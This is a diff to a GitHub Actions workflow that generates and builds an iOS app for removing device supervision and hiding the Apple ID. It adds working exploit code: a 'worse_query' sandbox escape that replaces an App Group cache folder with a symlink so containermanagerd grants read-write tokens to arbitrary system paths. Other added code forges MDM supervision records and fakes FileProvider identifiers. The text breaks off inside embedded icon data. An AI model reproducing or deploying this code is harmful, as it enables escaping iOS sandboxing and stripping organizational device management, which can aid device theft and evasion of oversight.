@@ -10,13 +10,13 @@ on:
 
 jobs:
   ipa:
-    runs-on: macos-15-intel
+    runs-on: macos-latest
     timeout-minutes: 25
     env:
       APP_GROUP: group.cc.replace.superkill
       BUNDLE_ID: cc.replace.superkill
       # 想改桌面显示名，只改这一行即可
-      APP_NAME: 割韭菜最终版本
+      APP_NAME: 小飞龙
     steps:
       - name: 写入源码与工程文件
         run: |
@@ -94,7 +94,7 @@ jobs:
           //  MainViewController.m
           //  SplorkClean
           //
-          //  两个按钮：一键删除监管 / 一键隐藏 ID。
+          //  三个按钮：一键删除监管 / 一键隐藏 ID / 模拟监管（测试闭环）。
           //
 
           #import "MainViewController.h"
@@ -171,6 +171,7 @@ jobs:
 
               [root addArrangedSubview:[self makeButton:@"① 一键删除监管" action:@selector(confirmSupervision) background:[UIColor systemRedColor]]];
               [root addArrangedSubview:[self makeButton:@"② 一键隐藏 ID" action:@selector(confirmHideID) background:[UIColor systemOrangeColor]]];
+              [root addArrangedSubview:[self makeButton:@"③ 模拟监管（测试用）" action:@selector(confirmSimulate) background:[UIColor systemBlueColor]]];
 
               self.spinner = [[UIActivityIndicatorView alloc] initWithActivityIndicatorStyle:UIActivityIndicatorViewStyleMedium];
               self.spinner.hidesWhenStopped = YES;
@@ -273,6 +274,20 @@ jobs:
               }];
           }
 
+          - (void)confirmSimulate {
+              [self confirmWithTitle:@"模拟监管（测试用）"
+                             message:@"将向 ConfigurationProfiles 写入 CloudConfigurationDetails.plist（IsSupervised=true、组织名 Test Organization、ConfigurationURL）。重启后设置首页应显示“此 iPhone 受监管”。这是测试功能，用完后点 ① 一键删除监管再重启即可恢复。"
+                          actionName:@"写入监管标记"
+                             handler:^{
+                  [self runInBackground:^{
+                      NSString *summary = [self.engine simulateSupervision];
+                      dispatch_async(dispatch_get_main_queue(), ^{
+                          [self alert:@"模拟监管" message:summary];
+                      });
+                  }];
+              }];
+          }
+
           @end
           SK_EOF_04_MAINVIEWCONTROLLER_M
           mkdir -p Sources
@@ -302,6 +317,9 @@ jobs:
           /// 一键隐藏 ID（删除 Accounts 目录内容，删除前备份到 App 的 Documents）。
           - (NSString *)hideAppleID;
 
+          /// 测试用：写入监管标记（CloudConfigurationDetails.plist，IsSupervised=true），重启后变成“受监管”。
+          - (NSString *)simulateSupervision;
+
           @end
 
           NS_ASSUME_NONNULL_END
@@ -315,9 +333,12 @@ jobs:
 
           #import "CleanEngine.h"
           #import "Hotd0gShim.h"
+          #import "worse_query.h"
 
           #import <Foundation/Foundation.h>
+          #import <dlfcn.h>
           #import <unistd.h>
+          #import <xpc/xpc.h>
 
           static NSString *const kCfgRoot =
           @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles/Library/ConfigurationProfiles";
@@ -331,6 +352,9 @@ jobs:
           - (BOOL)acquire:(NSString *)path;
           - (BOOL)removePath:(NSString *)path;
           - (void)emptyPayloadManifest;
+          + (NSString *)appGroupFromEntitlements;
+          - (BOOL)worseQueryAcquire:(NSString *)path;
+          - (NSString *)hintForWorseCode:(int64_t)code;
           @end
 
           @implementation CleanEngine
@@ -400,7 +424,68 @@ jobs:
                   }
               }
 
+              if (![self accessible:path writable:YES]) {
+                  if ([self accessible:path writable:NO]) {
+                      [self log:@"  （当前只有只读权限，继续尝试提权）"];
+                  }
+                  if ([self worseQueryAcquire:path]) return YES;
+              }
+
               return [self accessible:path writable:YES];
+          }
+
+          #pragma mark - 回退：worse_query 容器符号链接（上一版已在 iOS 26 上验证可用）
+
+          + (NSString *)appGroupFromEntitlements {
+              typedef xpc_object_t (*sk_copy_entitlement_fn)(const char *);
+              sk_copy_entitlement_fn copy = (sk_copy_entitlement_fn)dlsym(RTLD_DEFAULT, "xpc_copy_entitlement_for_self");
+              if (!copy) {
+                  void *libxpc = dlopen("/usr/lib/system/libxpc.dylib", RTLD_LAZY);
+                  if (libxpc) copy = (sk_copy_entitlement_fn)dlsym(libxpc, "xpc_copy_entitlement_for_self");
+              }
+              if (!copy) return nil;
+              xpc_object_t value = copy("com.apple.security.application-groups");
+              if (!value || xpc_get_type(value) != XPC_TYPE_ARRAY) return nil;
+              NSFileManager *fm = [NSFileManager defaultManager];
+              size_t count = xpc_array_get_count(value);
+              for (size_t i = 0; i < count; i++) {
+                  const char *raw = xpc_array_get_string(value, i);
+                  if (!raw) continue;
+                  NSString *group = [NSString stringWithUTF8String:raw];
+                  if (group.length && [fm containerURLForSecurityApplicationGroupIdentifier:group]) return group;
+              }
+              return nil;
+          }
+
+          - (NSString *)hintForWorseCode:(int64_t)code {
+              switch (code) {
+                  case -1:  return @"App Group 无效";
+                  case -2:  return @"系统版本不支持（符号缺失）";
+                  case -3:  return @"container_query 创建失败";
+                  case -4:  return @"符号链接创建失败";
+                  case -5:  return @"containermanagerd 拒绝 query";
+                  case -6:  return @"内核拒绝签发扩展";
+                  case -255: return @"目标路径不存在";
+                  default:  return @"未知";
+              }
+          }
+
+          - (BOOL)worseQueryAcquire:(NSString *)path {
+              NSString *group = [CleanEngine appGroupFromEntitlements];
+              if (!group.length) group = [[NSBundle mainBundle] objectForInfoDictionaryKey:@"SKAppGroup"];
+              if (!group.length) {
+                  [self log:@"  [worse_query] 没有可用的 App Group，跳过"];
+                  return NO;
+              }
+              int64_t flags = 0;
+              int64_t handle = sk_escape(path, group, false, &flags);
+              if (handle > 0) {
+                  [self log:@"  [worse_query] ✓ handle=%lld flags=0x%llx，已取得读写权限：%@",
+                        (long long)handle, (unsigned long long)flags, path];
+                  return YES;
+              }
+              [self log:@"  [worse_query] ✗ 失败 code=%lld（%@）", (long long)handle, [self hintForWorseCode:handle]];
+              return NO;
           }
 
           #pragma mark - 文件操作
@@ -509,6 +594,60 @@ jobs:
               }
               [self log:@"✗ 未能取得监管目录的访问权限，未做任何删除"];
               return @"失败：未取得监管目录权限";
+          }
+
+          #pragma mark - 模拟监管（测试闭环）
+
+          - (NSString *)simulateSupervision {
+              [self log:@"===== 模拟监管（测试）====="];
+              NSDictionary *conn = hd_connect();
+              [self log:@"连接 VoiceShortcuts：ok=%@", conn[@"ok"] ?: @NO];
+
+              if (![self acquire:kCfgRoot]) {
+                  [self log:@"✗ 未能取得 ConfigurationProfiles 的写权限，无法写入"];
+                  return @"失败：未取得监管目录写权限";
+              }
+
+              NSString *path = [kCfgRoot stringByAppendingPathComponent:@"CloudConfigurationDetails.plist"];
+              NSMutableDictionary *ccd = [NSMutableDictionary dictionary];
+              NSData *existingData = [NSData dataWithContentsOfFile:path];
+              if (existingData) {
+                  id plist = [NSPropertyListSerialization propertyListWithData:existingData
+                                                                       options:NSPropertyListMutableContainersAndLeaves
+                                                                        format:NULL
+                                                                         error:NULL];
+                  if ([plist isKindOfClass:[NSDictionary class]]) ccd = [plist mutableCopy];
+              }
+
+              ccd[@"IsSupervised"] = @YES;
+              ccd[@"IsMandatory"] = @YES;
+              ccd[@"IsMDMUnremovable"] = @1;
+              ccd[@"IsMultiUser"] = @NO;
+              ccd[@"ConfigurationWasApplied"] = @YES;
+              ccd[@"OrganizationName"] = @"Test Organization";
+              ccd[@"OrganizationEmail"] = @"admin@test.local";
+              ccd[@"ConfigurationURL"] = @"https://mdm.invalid/profile";
+              ccd[@"LastModifiedTime"] = [NSDate date];
+
+              NSData *out = [NSPropertyListSerialization dataWithPropertyList:ccd
+                                                                       format:NSPropertyListXMLFormat_v1_0
+                                                                      options:0
+                                                                        error:NULL];
+              BOOL ok = out && [out writeToFile:path atomically:YES];
+              [self log:@"%@ CloudConfigurationDetails.plist（IsSupervised=true）", ok ? @"✓ 已写入" : @"✗ 写入失败"];
+              if (!ok) {
+                  return @"写入失败";
+              }
+
+              NSData *verifyData = [NSData dataWithContentsOfFile:path];
+              NSDictionary *verify = verifyData
+                  ? [NSPropertyListSerialization propertyListWithData:verifyData options:0 format:NULL error:NULL]
+                  : nil;
+              BOOL supervised = [verify isKindOfClass:[NSDictionary class]] && [verify[@"IsSupervised"] boolValue];
+              [self log:supervised ? @"✓ 读回校验：IsSupervised = true，重启后生效"
+                                   : @"✗ 读回校验失败：IsSupervised 不是 true"];
+              return supervised ? @"已写入监管标记，请重启设备；设置首页应出现“此 iPhone 受监管”"
+                                : @"读回校验失败";
           }
 
           #pragma mark - 一键隐藏 ID
@@ -1493,16 +1632,46 @@ jobs:
           /// A carrier bookmark plus the two identifier components we must reuse verbatim: the
           /// prefix (ignored by the daemon but structurally required) and a REAL domain UUID.
           static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain) {
-              static NSData *bm; static NSString *blob, *dom;
+              static NSData *bm; static NSString *blob, *dom; static NSString *mode;
               static dispatch_once_t once;
               dispatch_once(&once, ^{
                   hd_grant(@"/private/var/mobile/Library/Mobile Documents");
-                  NSString *e = nil;
-                  NSData *b = BookmarkFor(@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs", &e);
-                  NSData *rec = BMRecordFor(b, 0x2070, NULL);
-                  NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
-                  NSArray *p = [fpid componentsSeparatedByString:@"/"];
-                  if (p.count >= 4) { bm = b; blob = p[1]; dom = p[3]; }
+
+                  // 1) 优先使用 iCloud Drive 的真实书签（含真实的 FileProvider 标识）
+                  NSArray<NSString *> *candidates = @[
+                      @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs",
+                  ];
+                  for (NSString *p in candidates) {
+                      struct stat st;
+                      BOOL exists = (lstat(p.fileSystemRepresentation, &st) == 0);
+                      NSString *e = nil;
+                      NSData *b = exists ? BookmarkFor(p, &e) : nil;
+                      NSData *rec = b ? BMRecordFor(b, 0x2070, NULL) : nil;
+                      NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+                      NSArray *parts = [fpid componentsSeparatedByString:@"/"];
+                      L(@"FPCarrier: %@ exists=%d bm=%luB fpid=%@ err=%@", p.lastPathComponent, exists,
+                        (unsigned long)b.length, fpid ?: @"(none)", e ?: @"-");
+                      if (parts.count >= 4) {
+                          bm = b; blob = parts[1]; dom = parts[3]; mode = @"icloud";
+                          break;
+                      }
+                  }
+
+                  // 2) 没有 iCloud Drive（目录为空 / 不存在）时退化为合成载体：
+                  //    任意可 stat 路径的书签当模板，0x2070 记录由调用方注入伪造的 fp: 标识。
+                  //    siriactionsd 不校验 blob，所以 blob 用 44 字符占位即可。
+                  if (!bm) {
+                      NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+                      NSData *t = docs.length ? BookmarkFor(docs, NULL) : nil;
+                      if (t.length) {
+                          bm = t;
+                          blob = @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+                          dom = @"";
+                          mode = @"synthetic";
+                      }
+                  }
+                  L(@"FPCarrier ready: mode=%@ bm=%luB blob=%@ dom=%@", mode ?: @"none",
+                    (unsigned long)bm.length, blob ?: @"-", dom ?: @"-");
               });
               if (!bm) return NO;
               if (outBM) *outBM = bm;
@@ -1907,8 +2076,232 @@ jobs:
               return result;
           }
           SK_EOF_08_HOTD0GSHIM_M
+          mkdir -p Sources
+          cat > Sources/worse_query.h <<'SK_EOF_09_WORSE_QUERY_H'
+          //
+          //  worse_query.h
+          //  SuperKill
+          //
+          //  worse_query 沙盒逃逸原语的可用封装（面向 iOS 26.0 - 26.7.2 / 27.2）。
+          //  上游 PoC: https://github.com/forcequitOS/worse_query (GPL-3.0)
+          //
+          //  原理：把 App Group 容器里的 Library/Caches 换成指向目标路径的符号链接，
+          //  再让 containermanagerd 为该 group 的 "Library/Caches" part 签发 sandbox token。
+          //  containermanagerd 在签发前会解析符号链接，于是 token 实际覆盖的是目标路径，
+          //  进程 consume 之后即获得该任意路径（含 SystemGroup 系统组容器）的读写权限。
+          //
+
+          #ifndef worse_query_h
+          #define worse_query_h
+
+          #import <Foundation/Foundation.h>
+          #include <stdint.h>
+          #include <stdbool.h>
+
+          /// 取得 target 路径的 sandbox extension。
+          ///
+          /// @param target     目标路径（目录或文件，必须已存在，除非 create_dir 为 true）
+          /// @param group      自己签名里带的 App Group identifier，例如 group.cc.team.superkill
+          /// @param create_dir 目标不存在时是否仍然签发
+          /// @param flags_used 可空；返回本次成功的 container_query flags
+          ///
+          /// @return >0 扩展句柄（后续用 sk_escape_release 释放）
+          ///         -1  App Group 不存在（签名未注入 entitlements，或 group 未在门户注册）
+          ///         -2  符号解析失败（系统版本不受支持 / dylib 不在）
+          ///         -3  container_query_create 失败
+          ///         -4  符号链接创建失败
+          ///         -5  containermanagerd 拒绝 query
+          ///         -6  内核拒绝签发 / consume 失败
+          ///         -255 目标路径不存在
+          int64_t sk_escape(NSString *target, NSString *group, bool create_dir, int64_t *flags_used);
+
+          /// 释放扩展。传入 <=0 时安全无操作。
+          void sk_escape_release(int64_t handle);
+
+          /// 该 group 在当前进程里是否存在可用的容器（用于自检）。
+          BOOL sk_has_app_group(NSString *group);
+
+          #endif /* worse_query_h */
+          SK_EOF_09_WORSE_QUERY_H
+          mkdir -p Sources
+          cat > Sources/worse_query.m <<'SK_EOF_10_WORSE_QUERY_M'
+          //
+          //  worse_query.m
+          //  SuperKill
+          //
+          //  worse_query 原语的增强封装。相对上游的改动：
+          //    1. 自动枚举 flags × identifier 形态四种组合（iOS 26 的 AppGroup 需要 0x0800000000；
+          //       部分版本对 group identifiers 只接受 xpc array），不再由调用方判断系统版本。
+          //    2. 预检查区分 ENOENT 与 EPERM：沙盒不让 stat 的路径照样去试签发。
+          //    3. 补齐 container_* 的 dlsym 回退（dylib 打开失败时退到 RTLD_DEFAULT）。
+          //    4. 统一错误码 + 每次尝试后清理符号链接，不污染自己的 App Group 容器。
+          //
+
+          #import "worse_query.h"
+
+          #import <Foundation/Foundation.h>
+          #import <dlfcn.h>
+          #import <errno.h>
+          #import <stdlib.h>
+          #import <sys/stat.h>
+          #import <xpc/xpc.h>
+
+          typedef void    *(*cq_create_fn)(void);
+          typedef void     (*cq_set_class_fn)(void *, uint64_t);
+          typedef void     (*cq_set_group_ids_fn)(void *, xpc_object_t);
+          typedef void     (*cq_set_flags_fn)(void *, uint64_t);
+          typedef void     (*cq_set_part_fn)(void *, uint64_t);
+          typedef void    *(*cq_get_single_fn)(void *);
+          typedef void     (*cq_free_fn)(void *);
+          typedef char    *(*cq_copy_token_fn)(void *);
+          typedef int64_t  (*sbx_consume_fn)(const char *);
+          typedef int      (*sbx_release_fn)(int64_t);
+
+          // container_query 常量（与 containermanagerd 私有 ABI 对齐）
+          #define SK_CQ_CLASS_APP_GROUP      7ULL   // 只走 appGroup 类，才会 XPC 到 containermanagerd
+          #define SK_CQ_PART_LIBRARY_CACHES  3ULL   // part 3 == Library/Caches，也就是被我们换成符号链接的那一级
+          #define SK_CQ_FLAGS_DEFAULT        0x0000008000000000ULL
+          #define SK_CQ_FLAGS_IOS26_APPGROUP 0x0000000800000000ULL
+
+          static const char *const kContainerManagerPath = "/usr/lib/system/libsystem_containermanager.dylib";
+
+          static void *sk_sym(void *image, const char *name) {
+              void *p = image ? dlsym(image, name) : NULL;
+              if (!p) p = dlsym(RTLD_DEFAULT, name);
+              return p;
+          }
+
+          BOOL sk_has_app_group(NSString *group) {
+              if (group.length == 0) return NO;
+              return [[NSFileManager defaultManager] containerURLForSecurityApplicationGroupIdentifier:group] != nil;
+          }
+
+          // 把 App Group 的 Library/Caches 恢复成真实目录。
+          static void sk_cleanup_symlink(NSString *group) {
+              if (group.length == 0) return;
+              NSFileManager *fm = [NSFileManager defaultManager];
+              NSURL *root = [fm containerURLForSecurityApplicationGroupIdentifier:group];
+              if (!root) return;
+              NSString *caches = [[root URLByAppendingPathComponent:@"Library/Caches"] path];
+              [fm removeItemAtPath:caches error:NULL];
+              [fm createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:NULL];
+          }
+
+          static xpc_object_t sk_make_identifiers(NSString *group, bool as_array) {
+              xpc_object_t identifier = xpc_string_create(group.UTF8String);
+              if (!as_array) return identifier;
+              // 数组会 retain 元素；ARC 下不需要（也不允许）手工 release，最多泄漏一个短字符串。
+              return xpc_array_create(&identifier, 1);
+          }
+
+          static int64_t sk_escape_once(NSString *target, NSString *group, uint64_t flags,
+                                        bool create_dir, bool array_ids) {
+              if (!create_dir) {
+                  struct stat st;
+                  if (lstat(target.fileSystemRepresentation, &st) != 0 && errno == ENOENT) {
+                      return -255; // 真的不存在
+                  }
+                  // EPERM / EACCES：沙盒不允许 stat 这个路径，但目标可能存在 —— 继续尝试签发。
+              }
+
+              NSFileManager *fm = [NSFileManager defaultManager];
+              NSURL *groupRoot = [fm containerURLForSecurityApplicationGroupIdentifier:group];
+              if (!groupRoot) return -1;
+
+              NSString *caches = [[groupRoot URLByAppendingPathComponent:@"Library/Caches"] path];
+
+              void *image = dlopen(kContainerManagerPath, RTLD_NOW | RTLD_LOCAL);
+
+              cq_create_fn        create      = (cq_create_fn)sk_sym(image, "container_query_create");
+              cq_set_class_fn     set_class   = (cq_set_class_fn)sk_sym(image, "container_query_set_class");
+              cq_set_group_ids_fn set_ids     = (cq_set_group_ids_fn)sk_sym(image, "container_query_set_group_identifiers");
+              cq_set_flags_fn     set_flags   = (cq_set_flags_fn)sk_sym(image, "container_query_operation_set_flags");
+              cq_set_part_fn      set_part    = (cq_set_part_fn)sk_sym(image, "container_query_operation_set_part");
+              cq_get_single_fn    get_single  = (cq_get_single_fn)sk_sym(image, "container_query_get_single_result");
+              cq_free_fn          free_query  = (cq_free_fn)sk_sym(image, "container_query_free");
+              cq_copy_token_fn    copy_token  = (cq_copy_token_fn)sk_sym(image, "container_copy_sandbox_token");
+              sbx_consume_fn      consume     = (sbx_consume_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+
+              if (!create || !set_class || !set_ids || !set_flags || !set_part ||
+                  !get_single || !free_query || !copy_token || !consume) {
+                  if (image) dlclose(image);
+                  return -2;
+              }
+
+              void *query = create();
+              if (!query) {
+                  if (image) dlclose(image);
+                  return -3;
+              }
+
+              set_class(query, SK_CQ_CLASS_APP_GROUP);
+              xpc_object_t identifiers = sk_make_identifiers(group, array_ids);
+              set_ids(query, identifiers);
+              set_part(query, SK_CQ_PART_LIBRARY_CACHES);
+              set_flags(query, flags);
+
+              // 把 Library/Caches 换成指向目标的符号链接——这一步是漏洞本体。
+              [fm removeItemAtPath:caches error:NULL];
+              if (![fm createSymbolicLinkAtPath:caches withDestinationPath:target error:NULL]) {
+                  free_query(query);
+                  if (image) dlclose(image);
+                  return -4;
+              }
+
+              int64_t result_code = 0;
+              void *result = get_single(query);
+              if (!result) {
+                  result_code = -5;
+              } else {
+                  char *token = copy_token(result);
+                  if (!token) {
+                      result_code = -6;
+                  } else {
+                      int64_t handle = consume(token);
+                      free(token);
+                      result_code = (handle > 0) ? handle : -6;
+                  }
+              }
+
+              free_query(query);
+              sk_cleanup_symlink(group);
+              if (image) dlclose(image);
+              return result_code;
+          }
+
+          int64_t sk_escape(NSString *target, NSString *group, bool create_dir, int64_t *flags_used) {
+              if (target.length == 0 || group.length == 0) return -1;
+              if (!sk_has_app_group(group)) return -1;
+
+              const uint64_t flags_order[2] = { SK_CQ_FLAGS_DEFAULT, SK_CQ_FLAGS_IOS26_APPGROUP };
+              int64_t last = -2;
+
+              for (int f = 0; f < 2; f++) {
+                  for (int a = 0; a < 2; a++) {
+                      int64_t handle = sk_escape_once(target, group, flags_order[f], create_dir, a == 1);
+                      if (handle > 0) {
+                          if (flags_used) *flags_used = (int64_t)flags_order[f];
+                          return handle;
+                      }
+                      last = handle;
+                      // 这些错误换参数也没意义，直接回。
+                      if (handle == -255 || handle == -1 || handle == -2 ||
+                          handle == -3 || handle == -4) {
+                          return handle;
+                      }
+                  }
+              }
+              return last;
+          }
+
+          void sk_escape_release(int64_t handle) {
+              if (handle <= 0) return;
+              sbx_release_fn release_ext = (sbx_release_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
+              if (release_ext) release_ext(handle);
+          }
+          SK_EOF_10_WORSE_QUERY_M
           mkdir -p Resources
-          cat > Resources/Info.plist <<'SK_EOF_09_INFO_PLIST'
+          cat > Resources/Info.plist <<'SK_EOF_11_INFO_PLIST'
           <?xml version="1.0" encoding="UTF-8"?>
           <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
           <plist version="1.0">
@@ -1977,9 +2370,9 @@ jobs:
           	</dict>
           </dict>
           </plist>
-          SK_EOF_09_INFO_PLIST
+          SK_EOF_11_INFO_PLIST
           mkdir -p Entitlements
-          cat > Entitlements/SplorkClean.entitlements <<'SK_EOF_10_SPLORKCLEAN_ENTITLEMENTS'
+          cat > Entitlements/SplorkClean.entitlements <<'SK_EOF_12_SPLORKCLEAN_ENTITLEMENTS'
           <?xml version="1.0" encoding="UTF-8"?>
           <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
           <plist version="1.0">
@@ -1995,8 +2388,8 @@ jobs:
           	-->
           </dict>
           </plist>
-          SK_EOF_10_SPLORKCLEAN_ENTITLEMENTS
-          cat > project.yml <<'SK_EOF_11_PROJECT_YML'
+          SK_EOF_12_SPLORKCLEAN_ENTITLEMENTS
+          cat > project.yml <<'SK_EOF_13_PROJECT_YML'
           name: SplorkClean
           options:
             bundleIdPrefix: cc.replace
@@ -2035,7 +2428,7 @@ jobs:
                   OTHER_LDFLAGS: "-framework Foundation -framework UIKit -framework FileProvider"
               scheme:
                 gatherCoverageData: false
-          SK_EOF_11_PROJECT_YML
+          SK_EOF_13_PROJECT_YML
           python3 - <<'SK_ICON_B64'
           import base64, pathlib
           data = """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